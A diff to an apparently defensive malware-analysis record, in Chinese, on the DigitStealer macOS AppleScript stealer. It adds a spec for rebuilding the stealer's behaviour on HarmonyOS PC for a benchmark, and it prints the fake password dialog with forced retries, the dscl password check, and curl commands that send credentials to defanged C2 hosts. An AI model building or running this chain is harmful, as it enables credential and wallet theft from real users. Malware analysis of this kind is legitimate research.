@@ -25,6 +25,8 @@ analysis_depth: deep_byte_verified
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_REWRITE_EVIDENCE
 audit_date: 2026-12-07
+behavior_5class: "行为1A·原生/脚本假密码框"
+harmony_demo_mapping: "黑1A ArkUI 假系统密码框：用 CustomDialog/模态 TitledWindow，密码隐藏输入框加“确定”单按钮、禁用关闭，并用 dscl 式的实时校验加无限重试；同时用黑2 把凭据暂存到 /tmp 并后台 curl 外传；再以 Cloudflare Pages 托管第二阶段 .aspx 脚本，回连下发 Ledger 钱包调包逻辑。"
 ---
 # [sample] DigitStealer_CloudflareLedger_498d271d（839KB AppleScript八维窃密+Cloudflare Pages托管Ledger钱包调包脚本）
 
@@ -88,3 +90,29 @@ audit_date: 2026-12-07
 - 静态命中清单中的 keychain_theft、app_data_harvest、browser_or_wallet_theft 在 GT 的 1ststage.scpt beh_hits 中无直接命令对应，只能依赖 GT 未展开的 2stage–4stage.js 与 DynamicLake.dmg，当前属未证实标签。
 - E1 哈希不符已通过落盘修正指向内层 scpt；E8 的 source-pool/parent 字段在 GT 中不存在，无法核验。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`行为1A·原生/脚本假密码框`
+- **方案 A 归属赛道**：`密码框诱导`（细分类型：`ui_fake_password_modal`）
+- **对应鸿蒙 PC 模拟目标**：黑1A ArkUI 假系统密码框：用 CustomDialog/模态 TitledWindow，密码隐藏输入框加“确定”单按钮、禁用关闭，并用 dscl 式的实时校验加无限重试；同时用黑2 把凭据暂存到 /tmp 并后台 curl 外传；再以 Cloudflare Pages 托管第二阶段 .aspx 脚本，回连下发 Ledger 钱包调包逻辑。
+- **界面诱骗规格（UI 复现要素）**：窗口载体：AppleScript `display dialog` 弹出的原生 NSAlert 模态框（非自绘，系统级观感）；图标：`with icon note`（系统注意图标）；正文：[实测字节] "Please enter your password to continue:"；输入框：`default answer "" with hidden answer`（密码隐藏、仅回显圆点）；按钮：`buttons {"OK"} default button "OK"`，无取消或关闭路径，强制用户输入；错误态：[实测字节] "Incorrect password[.] Please try again:" 后立即重弹，循环直至 `/usr/bin/dscl /Local/Default -authonly` 校验通过。鸿蒙 ArkUI 对应：`TextInput({type: InputType.Password})` + 禁用返回键 + 仅“确定”按钮，失败文案复刻。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): DigitStealer.zip 释放首阶段 498d271d_1ststage.scpt（MD 记为 839KB AppleScript），诱导用户以 osascript 打开；脚本内含 Ledger 调包下发地址 [实测字节] `set ledgerScriptURL to "hxxps://67e5143a9ca7d2240c137ef80f2641d6[.]pages[.]dev/32f763b45cec3531f39b5365edf2c97e[.]aspx"`，即用 Cloudflare Pages 托管恶意页做钱包调包。
+- Step 2 (身份伪装/绕过): 以系统原生对话框（`with icon note`）出现，观感等同 macOS 系统凭据提示，无任何应用品牌或签名痕迹；同时用 `short user name of (system info)` 取当前用户名，使后续验密与文案可个性化，降低戒心。
+- Step 3 (诱骗界面与交互): 弹 `display dialog promptFirst default answer "" with hidden answer buttons {"OK"} default button "OK" with icon note`，正文为 "Please enter your password to continue:"；输错即弹 "Incorrect password[.] Please try again:"，无跳过路径，形成 infinite_password_retry_loop，直到密码真的正确才停止。
+- Step 4 (关键系统API/命令调用): 用 `do shell script "/usr/bin/dscl /Local/Default -authonly " & userName & " " & quoted form of userPassword` 实时验证密码真假；用 `system_profiler SPHardwareDataType | awk -F': ' '/Hardware UUID/ {print $2}' | md5` 生成 hwid；用 `uuidgen | md5` 生成 /tmp 下的暂存目录与 zip 名；并把 `/tmp/wid.txt` 末行读作 wid。
+- Step 5 (窃密/持久化/外传): 以 `nohup curl --retry 10 --retry-delay 10 --max-time 10` 将凭据 POST 至 [实测字节] `hxxps://goldenticketsshop[.]com/api/credentials`；打包数据（maxFileSize 100000、uploadCurlFlags 含 `--max-time 3600`）上行至 `/api/grabber`，暂存于 `/tmp/<uuidgen-md5>[.]zip`；MD 元数据另记 launch_agent_persistence，用于驻留重连。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- AppleScript 明文实测：`display dialog promptFirst default answer "" with hidden answer buttons {"OK"} default button "OK" with icon note`，其中 demo 文案 `promptFirst` 和错误文案 `promptWrong` 都来自脚本字节。
+- 验密实测：`do shell script "/usr/bin/dscl /Local/Default -authonly " & userName & " " & quoted form of userPassword`，本地真校验、可无限重试。
+- 指纹与暂存实测：`system_profiler SPHardwareDataType ... Hardware UUID ... md5` 生成 hwid，`uuidgen | md5` 生成 `/tmp/<md5>` 与 `/tmp/<md5>[.]zip`。
+- C2 实测（已 defang）：`hxxps://67e5143a9ca7d2240c137ef80f2641d6[.]pages[.]dev/32f763b45cec3531f39b5365edf2c97e[.]aspx`（Ledger 调包）、`hxxps://goldenticketsshop[.]com/api/credentials`、`/api/grabber`。
+
+> **静态 vs 动态边界诚实声明**：弹窗原文、dscl 验密命令、curl 参数与 C2 端点均由本轮 .scpt 静态明文直接证实（deep_byte_verified）；但 text_preview 在 nohup curl 处截断，Grabber 具体窃取文件清单、LaunchAgent plist 内容与钱包调包注入细节未在本轮直出，需回看完整 839KB 脚本，相关持久化仅以 MD 元数据记录为据。
+<!-- HARMONYOS_REPRO_END -->
